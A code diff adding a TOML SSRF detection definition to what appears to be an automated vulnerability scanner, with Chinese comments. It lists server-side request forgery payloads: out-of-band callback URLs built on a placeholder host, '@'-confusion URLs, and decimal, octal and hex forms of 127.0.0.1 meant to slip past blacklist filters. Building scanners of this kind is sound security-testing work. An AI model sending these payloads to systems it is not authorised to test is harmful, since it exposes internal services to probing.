@@ -1,0 +1,38 @@
+# SSRF 检测定义 —— 声明式深度**追加**硬编码阶梯。
+# payloadgen.LADDERS["ssrf"] 已有 internal-probe / file-scheme / dns-rebind-safe;
+# 这里补硬编码缺的两个维度: 带外确认 (oast) 与 IP 混淆。同 id 不覆盖, 只追加。
+[detection]
+class = "ssrf"
+name = "SSRF · 服务端请求伪造"
+role = "injection-agent"
+severity = "high"
+
+[detection.applicable]
+param_kinds = ["query", "form", "json"]
+min_surface = "parameter"
+
+[[detection.depths]]
+id = "oast"
+notes = "先用 oast_create 取回调地址, 再把 oast_url 传给 generate_payloads 代入 {oast}; 收到回调才算可达"
+payloads = [
+  "http://{oast}/",
+  "//{oast}/",
+  "http://{oast}@127.0.0.1/",
+  "http://127.0.0.1@{oast}/",
+]
+
+[[detection.depths]]
+id = "ip-obfuscation"
+notes = "十进制/八进制/十六进制/短写 IP, 绕过黑名单式过滤; 目标是本机回环, 只读探测可达性"
+payloads = [
+  "http://2130706433/",
+  "http://0177.0.0.1/",
+  "http://0x7f.0.0.1/",
+  "http://127.1/",
+]
+
+[detection.verdict]
+technique_map = { oast = "ssrf-oast", ip-obfuscation = "ssrf-internal" }
+
+[detection.evidence_contract]
+required = ["pairs", "parameter", "location"]
